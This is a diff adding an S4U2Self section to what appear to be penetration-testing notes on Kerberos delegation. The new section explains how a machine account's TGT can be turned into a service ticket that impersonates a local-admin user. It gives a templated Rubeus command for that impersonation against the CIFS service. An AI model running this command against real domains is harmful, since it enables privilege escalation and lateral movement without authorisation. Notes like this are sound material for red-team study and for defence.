@@ -4,3 +4,12 @@
 * Service for user to proxy (24U2Proxy)
     * Allows a  service to get a TGS on behalf of a user to a different service
 
+# S4U2SELF 
+
+* If you have a TGT for a machine ($) account, and pass the ticket into a logon session, you can't access the C$ share on the machine itself because machines don't have remote local admin access to themselves. 
+
+* Use S4U2SELF with `/self` to get a TGS for a different user that has local admin to the server you're attacking
+
+```
+Rubeus.exe s4u /impersonateuser:<user to impersonate> /self /altservice:cifs/<server FQDN> /user:<machine account> /ticket:<TGT of machine account> /nowrap
+```
